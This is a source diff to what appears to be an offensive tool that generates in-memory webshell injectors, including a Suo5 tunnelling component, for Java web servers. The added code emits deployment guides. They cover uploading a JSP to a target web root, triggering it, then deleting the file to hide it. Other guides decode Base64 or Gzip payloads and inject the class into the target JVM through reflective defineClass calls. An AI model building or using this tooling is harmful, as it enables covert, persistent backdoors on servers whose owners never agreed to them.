@@ -822,10 +822,8 @@ public class Main {
         if ("jsp".equals(packer) || "JSP".equals(packer) || packer.contains("JSP")) {
             sb.append("Deploy: Upload the generated ").append(packer.contains("JSPX") ? ".jspx" : ".jsp")
                     .append(" into the web root and request it once via HTTP GET to register the in-memory Suo5 component, then remove the file from disk.");
-        } else if ("class".equals(packer)) {
-            sb.append("Deploy: Load the generated Injector .class bytes into the target JVM and instantiate its no-arg constructor.");
         } else {
-            sb.append("Deploy: ").append(deployInstruction(packer));
+            appendDeployGuideSection(sb, packer, result.getInjectorClassName());
         }
         return sb.toString();
     }
@@ -1654,12 +1652,58 @@ public class Main {
             sb.append("Deploy: Upload the generated ")
                     .append(packer.contains("JSPX") ? ".jspx" : ".jsp")
                     .append(" into the web root and request it once via HTTP GET to register the in-memory component, then remove the file from disk.");
-        } else if ("class".equals(packer)) {
-            sb.append("Deploy: Load the generated Injector .class bytes into the target JVM and instantiate its no-arg constructor.");
         } else {
-            sb.append("Deploy: ").append(deployInstruction(packer));
+            appendDeployGuideSection(sb, packer, result.getInjectorClassName());
         }
         return sb.toString();
+    }
+
+    private static void appendDeployGuideSection(StringBuilder sb, String packer, String injectorClassName) {
+        if ("class".equals(packer)) {
+            sb.append("Deploy: Load the generated Injector .class bytes into the target JVM and instantiate its no-arg constructor.\n");
+            sb.append("#### Deployment Steps\n");
+            sb.append("1. Prerequisite: Raw .class payloads require an existing JVM bytecode execution entry. To deploy directly into a web root without an existing entry, switch the Packer to JSP or JSPX.\n");
+            sb.append("2. Option A (Connected Java Site): Open Code Execution -> Class Bytecode on an existing site and upload/execute the generated .class file.\n");
+            sb.append("3. Option B (Custom Loader Entry): Resolve the target ClassLoader and define + instantiate the injector class:\n");
+            sb.append("```java\n");
+            sb.append("byte[] bytes = java.nio.file.Files.readAllBytes(java.nio.file.Paths.get(\"injector.class\"));\n");
+            sb.append("ClassLoader cl = Thread.currentThread().getContextClassLoader();\n");
+            sb.append("java.lang.reflect.Method define = ClassLoader.class.getDeclaredMethod(\"defineClass\", String.class, byte[].class, int.class, int.class);\n");
+            sb.append("define.setAccessible(true);\n");
+            sb.append("Class<?> cls = (Class<?>) define.invoke(cl, \"").append(injectorClassName).append("\", bytes, 0, bytes.length);\n");
+            sb.append("cls.getDeclaredConstructor().newInstance();\n");
+            sb.append("```");
+            return;
+        }
+        sb.append("Deploy: ").append(deployInstruction(packer));
+        if ("base64".equals(packer) || Packers.DefaultBase64.equals(packer)
+                || Packers.Base64URLEncoded.equals(packer) || Packers.GzipBase64.equals(packer)) {
+            sb.append("\n#### Deployment Steps\n");
+            sb.append("1. Prerequisite: Encoded class payloads require an existing JVM bytecode loading entry. For direct file deployment into a web root, switch the Packer to JSP or JSPX.\n");
+            sb.append("2. Option A (Connected Java Site): Decode the artifact to a .class file (or pass bytes directly) and load it via Code Execution -> Class Bytecode.\n");
+            sb.append("3. Option B (Target JVM Loader Snippet): Decode with the target application ClassLoader and invoke the no-arg constructor:\n");
+            sb.append("```java\n");
+            if (Packers.Base64URLEncoded.equals(packer)) {
+                sb.append("byte[] bytes = java.util.Base64.getUrlDecoder().decode(payload.trim());\n");
+            } else if (Packers.GzipBase64.equals(packer)) {
+                sb.append("byte[] gz = java.util.Base64.getDecoder().decode(payload.trim());\n");
+                sb.append("java.io.ByteArrayOutputStream baos = new java.io.ByteArrayOutputStream();\n");
+                sb.append("try (java.util.zip.GZIPInputStream gis = new java.util.zip.GZIPInputStream(new java.io.ByteArrayInputStream(gz))) {\n");
+                sb.append("    byte[] buf = new byte[4096];\n");
+                sb.append("    int n;\n");
+                sb.append("    while ((n = gis.read(buf)) != -1) baos.write(buf, 0, n);\n");
+                sb.append("}\n");
+                sb.append("byte[] bytes = baos.toByteArray();\n");
+            } else {
+                sb.append("byte[] bytes = java.util.Base64.getDecoder().decode(payload.trim());\n");
+            }
+            sb.append("ClassLoader cl = Thread.currentThread().getContextClassLoader();\n");
+            sb.append("java.lang.reflect.Method define = ClassLoader.class.getDeclaredMethod(\"defineClass\", String.class, byte[].class, int.class, int.class);\n");
+            sb.append("define.setAccessible(true);\n");
+            sb.append("Class<?> cls = (Class<?>) define.invoke(cl, \"").append(injectorClassName).append("\", bytes, 0, bytes.length);\n");
+            sb.append("cls.getDeclaredConstructor().newInstance();\n");
+            sb.append("```");
+        }
     }
 
     private static String deployInstruction(String packer) {
